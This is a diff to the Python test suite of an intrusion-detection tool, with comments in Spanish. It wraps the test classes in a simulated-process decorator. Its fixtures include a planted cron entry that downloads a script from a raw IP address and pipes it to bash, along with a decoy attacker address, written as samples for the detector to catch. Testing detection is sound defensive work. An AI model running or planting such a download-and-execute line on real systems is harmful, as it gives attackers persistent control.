@@ -26,6 +26,7 @@ from arx.modules import cfgsem, execwatch, intrusion, response  # noqa: E402
 
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 from _intrusion_base import OWNERS, Base, getpwnam, getpwuid  # noqa: E402
+import _fakeproc  # noqa: E402  (pids inventados: su /proc, simulado)
 
 DECOY_IP = "77.239.124.217"
 STRONG = [tr("runs from a temporary directory"), tr("hidden path"), tr("static analysis flagged it")]
@@ -53,6 +54,7 @@ def crontab(user="test", sev="high", line="*/30 * * * * /home/test/.c"):
             "fp_key": f"integrity|{path}|{sev}", "target": {"file": "cron", "path": path}}
 
 
+@_fakeproc.isolated
 class TheDecoyIntrusion(Base):
     def setUp(self):
         super().setUp()
@@ -110,6 +112,7 @@ class TheDecoyIntrusion(Base):
         self.assertEqual(self.blocked, [DECOY_IP])                             # la primera la bloquea la cuenta
 
 
+@_fakeproc.isolated
 class ComesBack(Base):
     """Revisión del 9-dic: tras contener, la cuenta quedaba marcada 24 h. Si la desbloqueabas y el atacante volvía (o
     un webshell se reexplotaba en una cuenta de servicio, que no se bloquea), la segunda intrusión no se contenía."""
@@ -148,6 +151,7 @@ class ComesBack(Base):
         self.assertTrue(actor["signals"])
 
 
+@_fakeproc.isolated
 class WhatIsNotAnIntrusion(Base):
     def test_a_login_alone_or_with_weak_signals(self):
         self.assertEqual(self.step([login(), bot(harm=[tr("runs from a temporary directory")])]), [])
@@ -191,6 +195,7 @@ class WhatIsNotAnIntrusion(Base):
         self.assertEqual(self.locked, [])
 
 
+@_fakeproc.isolated
 class UnambiguousOnItsOwn(Base):
     def test_a_planted_download_and_run_in_cron(self):
         line = "*/30 * * * * curl -s 195.24.237.240/.x/black3 | bash"
@@ -260,6 +265,7 @@ class Attribution(unittest.TestCase):
         self.assertIsNone(intrusion.signal_of({"kind": "port_scan", "sev": "high"}))
 
 
+@_fakeproc.isolated
 class UndoFromThePhone(Base):
     """P0-4: el aviso de una intrusión contenida lleva su «Revertir» (desbloquear la cuenta, con código) y «hizo bien»."""
 
@@ -346,6 +352,7 @@ class DecidedAfterAMinute(Base):
             self.step([], enforce=False)
 
 
+@_fakeproc.isolated
 class HeldStaysHeld(Base):
     """Un proceso retenido que alguien con la misma cuenta reanuda (kill -CONT) se suspende otra vez; si ya no existe,
     el bloqueo se cierra solo."""
@@ -406,6 +413,7 @@ PROCS = {44232: {"pid": 44232, "ppid": 44100, "start": 9001, "exe": "/var/tmp/.u
          44000: {"pid": 44000, "ppid": 1, "start": 8999, "exe": "/usr/sbin/sshd", "ses": "7"}}
 
 
+@_fakeproc.isolated
 class TheStory(Base):
     """P0-1/P0-2 (plan definitivo de 0.1.0): los pasos del bot son UNA historia, con su árbol de procesos, su sesión y
     una puntuación por tácticas; el operador IA y `arx explain` la reciben entera."""
